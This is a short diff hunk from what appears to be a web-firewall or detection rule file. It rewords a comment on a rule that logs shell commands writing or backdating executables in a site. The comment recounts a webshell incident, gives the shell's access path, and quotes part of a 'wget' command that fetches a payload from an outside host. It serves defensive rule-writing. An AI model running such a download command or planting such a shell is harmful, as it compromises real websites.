@@ -1931,7 +1931,7 @@ end
 
 -- ===== 331 (line 8750)
 -- Rule 331 — a shell command that writes an executable file into the site or
--- backdates one (logonly). The a site webshell (2026-10-08, a WPCode
+-- backdates one (logonly). The webshell of one site (2026-10-08, a WPCode
 -- snippet serving a file manager and a terminal at /?dark&term=1) wrote its
 -- droppers with commands POSTed in a form field, and rules 310-317 read the
 -- query string only: a replay of `wget -q https://kaye1337.pages.dev/stfu/m.jpg
